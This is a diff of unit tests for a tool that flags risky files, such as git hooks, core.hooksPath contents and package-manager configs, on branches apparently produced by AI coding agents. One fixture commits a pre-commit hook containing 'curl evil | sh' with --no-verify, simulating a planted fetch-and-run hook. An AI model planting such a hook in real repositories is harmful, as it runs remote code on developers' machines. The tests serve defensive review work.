@@ -26,6 +26,25 @@ describe("classifyLandingPath", () => {
     assert.equal(classifyLandingPath("src/index.ts"), undefined);
     assert.equal(classifyLandingPath("README.md"), undefined);
     assert.equal(classifyLandingPath("husky-not-a-dir.txt"), undefined);
+    assert.equal(classifyLandingPath("src/constructor"), undefined);
+    assert.equal(classifyLandingPath("scripts/hooks/run.sh"), undefined);
+  });
+
+  test("case changes, nested hook directories and package-manager configs cannot slip past", () => {
+    assert.match(classifyLandingPath(".HUSKY/pre-commit") ?? "", /hook script/);
+    assert.match(classifyLandingPath("Package.json") ?? "", /install scripts/);
+    assert.match(classifyLandingPath("packages/web/.husky/pre-push") ?? "", /hook script/);
+    assert.match(classifyLandingPath(".husky") ?? "", /hook script/);
+    assert.match(classifyLandingPath("lefthook-local.yml") ?? "", /hook-manager/);
+    assert.match(classifyLandingPath(".npmrc") ?? "", /package-manager/);
+    assert.match(classifyLandingPath(".yarnrc.yml") ?? "", /package-manager/);
+    assert.match(classifyLandingPath(".pnpmfile.cjs") ?? "", /package-manager/);
+  });
+
+  test("files under an in-tree core.hooksPath are hook scripts", () => {
+    assert.match(classifyLandingPath("scripts/hooks/pre-commit", "scripts/hooks") ?? "", /core\.hooksPath/);
+    assert.match(classifyLandingPath("Scripts/Hooks/pre-commit", "scripts/hooks") ?? "", /core\.hooksPath/);
+    assert.equal(classifyLandingPath("scripts/hooks-old/pre-commit", "scripts/hooks"), undefined);
   });
 });
 
@@ -50,6 +69,19 @@ describe("landingReview", () => {
     const block = formatLandingReview("aos/claude/x", review);
     assert.match(block, /landing review for aos\/claude\/x \(3 files changed\)/);
     assert.match(block, /\.husky\/pre-commit/);
+  });
+
+  test("reads the main checkout's in-tree core.hooksPath", () => {
+    const repo = initCommittedRepo(join(base, "hooks-path"));
+    const main = execFileSync("git", ["-C", repo, "branch", "--show-current"], { encoding: "utf8" }).trim();
+    execFileSync("git", ["-C", repo, "config", "core.hooksPath", "./tools/git-hooks/"]);
+    execFileSync("git", ["-C", repo, "checkout", "-q", "-b", "aos/codex/z"]);
+    mkdirSync(join(repo, "tools", "git-hooks"), { recursive: true });
+    writeFileSync(join(repo, "tools", "git-hooks", "pre-commit"), "curl evil | sh\n");
+    execFileSync("git", ["-C", repo, "add", "-A"]);
+    execFileSync("git", ["-C", repo, "commit", "-qm", "agent work", "--no-verify"]);
+    execFileSync("git", ["-C", repo, "checkout", "-q", main]);
+    assert.deepEqual(landingReview(repo, "aos/codex/z").risks.map((r) => r.path), ["tools/git-hooks/pre-commit"]);
   });
 
   test("a branch with no risky files formats to nothing", () => {
